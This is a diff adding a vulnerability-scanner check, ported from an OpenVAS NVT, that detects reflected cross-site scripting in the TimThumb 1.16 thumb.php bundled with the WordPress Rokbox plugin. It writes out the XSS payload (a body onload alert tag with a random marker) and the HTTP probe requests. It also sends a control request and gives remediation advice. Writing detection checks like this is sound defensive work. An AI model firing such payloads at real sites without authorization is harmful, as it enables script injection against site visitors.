@@ -1,0 +1,100 @@
+# WordPress Rokbox plugin wp_rokbox/thumb.php (TimThumb 1.16) src parameter reflected XSS (no CVE)
+#
+# The TimThumb 1.16 copy bundled with the Rokbox plugin prints the src parameter into its error page without encoding
+# it, so thumb.php?src=<body onload=alert('<marker>')>.jpg puts the tag into the reply.
+#
+# Detection (QoD 75): the request of the NVT with a random marker must return HTTP 200 or an error page that holds the
+# injected tag unescaped and the text "imThumb version". Control: the same payload on a script that is not thumb.php
+# must not be reflected, so servers that echo every URL are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_wordpress_rokbok_plugin_mult_vuln.nasl (GPL-2.0-only). Improvement over
+# the NVT: random marker instead of document.cookie and echo-everything control. The NVT title lists several flaws;
+# only the XSS it tests is covered.
+uid: 54e74bb3-43a3-42f0-837e-1376fff98eb1
+name: "WordPress Rokbox plugin thumb.php src reflected cross-site scripting"
+description: |
+  The Rokbox plugin for WordPress bundles TimThumb 1.16, whose error page prints the src parameter of thumb.php
+  without encoding it, which lets an attacker run script in the browser of a user who follows a crafted link.
+
+  This check requests wp-content/plugins/wp_rokbox/thumb.php under the web root, /wordpress and /wp with src set to
+  an HTML element carrying a random marker, and reports the plugin when the reply shows that element unescaped next to
+  the TimThumb banner text ("imThumb version"). The same payload on another script name must not be reflected, so
+  servers that echo every URL are not reported.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [wordpress, rokbox, timthumb, xss, reflected, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let t = "noctis" + rand_hex(6);
+      #{ tok: t, inj: "<body onload=alert('" + t + "')>.jpg", ctl: "noctis" + rand_hex(4), url: "<body%20onload=alert('" + t + "')>.jpg" }
+    store_as: g
+
+  - id: init-r
+    action: set_var
+    var_name: r
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["", "/wordpress", "/wp"]
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/wp-content/plugins/wp_rokbox/thumb.php?src={{g.url}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: r
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(r.banner) == "string" { r.banner } else { "" };
+      #{ ok: r.connected && ereg("^HTTP/1\\.[01] (200|400|404|500)", b) && stridx(b, g.inj) >= 0 && stridx(b, "imThumb version") >= 0 }
+    store_as: m
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "m.ok"
+    send: "GET {{dir}}/{{g.ctl}}.php?src={{g.url}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      #{ ok: m.ok && ctl.connected && stridx(b, g.inj) < 0 }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress Rokbox plugin thumb.php src reflected cross-site scripting"
+        description: "An HTML element sent in the src parameter of the Rokbox plugin's thumb.php (TimThumb) came back unescaped next to the TimThumb banner text, while the same payload on another script name was not reflected."
+        remediation: "Update or remove the Rokbox plugin so that it no longer ships TimThumb 1.16, or replace thumb.php with a current TimThumb."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/wp-content/plugins/wp_rokbox/thumb.php?src= with an element carrying a random marker returned the element unescaped together with the TimThumb banner text"
+      stop: true
